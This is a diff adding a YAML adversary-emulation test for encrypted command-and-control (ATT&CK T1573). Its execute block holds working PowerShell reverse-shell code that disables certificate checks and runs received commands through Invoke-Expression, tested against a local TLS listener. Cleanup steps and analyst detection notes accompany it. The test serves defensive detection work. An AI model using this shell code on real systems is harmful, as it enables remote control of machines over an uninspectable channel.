@@ -1,0 +1,102 @@
+attack_technique: T1573
+display_name: Encrypted Channel
+tactics:
+  - command-and-control
+description: Adversaries encrypt command and control (TLS, custom crypto) so its content cannot be inspected.
+defenses:
+  - TLS inspection where policy allows.
+  - JA3/JA4 fingerprinting and certificate analytics.
+tests:
+  - id: 28793913-2394-4d6f-b4d0-bfc0fe9c8427
+    name: PowerShell reverse shell over TLS to a local listener
+    description: Connects a PowerShell reverse shell to a TLS listener with SslStream, accepting any certificate;
+      the listener sends whoami, the shell runs it and returns the output over the encrypted channel.
+    source:
+      type: art
+      art_guid: 21caf58e-87ad-440c-a6b8-3ac259964003
+      art_name: OpenSSL C2
+      changes: The test runs its own TLS listener on 127.0.0.1 with a self-signed certificate and sends one command
+        (ART connects to 127.0.0.1:443, where nothing listens, and its unquoted '$server_ip = 127.0.0.1' does not
+        parse); the shell code is ART's; success checks the listener got the output; cleanup removes the certificate.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      server_ip:
+        description: Listener address.
+        type: string
+        default: 127.0.0.1
+      server_port:
+        description: Listener port.
+        type: integer
+        default: '443'
+    dependencies:
+      - check: 'if (Get-NetTCPConnection -LocalPort #{server_port} -State Listen -ErrorAction SilentlyContinue) {
+          exit 1 } else { exit 0 }'
+        shell: powershell
+        description: Nothing listens on the port
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1573"
+        New-Item -ItemType Directory $d -Force | Out-Null
+        $cert = New-SelfSignedCertificate -DnsName fakedomain.example -CertStoreLocation Cert:\CurrentUser\My
+        Set-Content "$d\thumb.txt" $cert.Thumbprint
+        $job = Start-Job -ArgumentList $cert.Thumbprint, #{server_port}, $d -ScriptBlock { param($t, $p, $d)
+          $c = Get-Item "Cert:\CurrentUser\My\$t"; $l = [Net.Sockets.TcpListener]::new([Net.IPAddress]::Loopback, $p); $l.Start()
+          $cl = $l.AcceptTcpClient(); $s = [Net.Security.SslStream]::new($cl.GetStream(), $false)
+          $s.AuthenticateAsServer($c, $false, [Security.Authentication.SslProtocols]::Tls12, $false); $buf = New-Object byte[] 65536
+          [void]$s.Read($buf, 0, $buf.Length); $w = [Text.Encoding]::ASCII.GetBytes("whoami"); $s.Write($w, 0, $w.Length); $s.Flush()
+          Start-Sleep -Seconds 3; $n = $s.Read($buf, 0, $buf.Length); [Text.Encoding]::ASCII.GetString($buf, 0, $n) | Set-Content "$d\server.log"
+          $s.Close(); $cl.Close(); $l.Stop() }
+        Start-Sleep -Seconds 3
+        try {
+          $socket = New-Object Net.Sockets.TcpClient("#{server_ip}", #{server_port})
+          $stream = $socket.GetStream()
+          $sslStream = New-Object System.Net.Security.SslStream($stream, $false, ({$True} -as [Net.Security.RemoteCertificateValidationCallback]))
+          $sslStream.AuthenticateAsClient("fakedomain.example", $null, "Tls12", $false)
+          $writer = New-Object System.IO.StreamWriter($sslStream)
+          $writer.Write("PS " + (Get-Location).Path + "> ")
+          $writer.Flush()
+          [byte[]]$bytes = 0..65535 | ForEach-Object { 0 }
+          while (($i = $sslStream.Read($bytes, 0, $bytes.Length)) -ne 0) {
+            $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes, 0, $i)
+            $sendback = (Invoke-Expression $data | Out-String) 2>&1
+            $sendback2 = $sendback + "PS " + (Get-Location).Path + "> "
+            $sendbyte = ([Text.Encoding]::ASCII).GetBytes($sendback2)
+            $sslStream.Write($sendbyte, 0, $sendbyte.Length); $sslStream.Flush()
+          }
+        } catch { }
+        $job | Wait-Job -Timeout 30 | Out-Null
+        $job | Remove-Job -Force
+        $got = Get-Content "$d\server.log" -Raw -ErrorAction SilentlyContinue
+        Write-Output "Listener received: $got"
+        if ($got -notmatch [regex]::Escape($env:USERNAME)) { exit 1 }
+        exit 0
+      timeout_seconds: 180
+    success_criteria: The TLS listener receives the whoami output from the shell.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1573"
+        if (Test-Path "$d\thumb.txt") { Remove-Item "Cert:\CurrentUser\My\$((Get-Content "$d\thumb.txt").Trim())" -DeleteKey -ErrorAction SilentlyContinue }
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1573") { exit 1 }
+        if (Get-ChildItem Cert:\CurrentUser\My | Where-Object Subject -eq "CN=fakedomain.example") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: PowerShell processes holding outbound TLS connections with SslStream and certificate validation disabled,
+        interactive command patterns over TLS to unusual ports or hosts, and self-signed certificates on C2 endpoints
+        (JA3/JA3S).
+      false_positives: Many apps use TLS; PowerShell keeping a long-lived TLS session to a non-proxy endpoint is unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1573/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1573/T1573.yaml
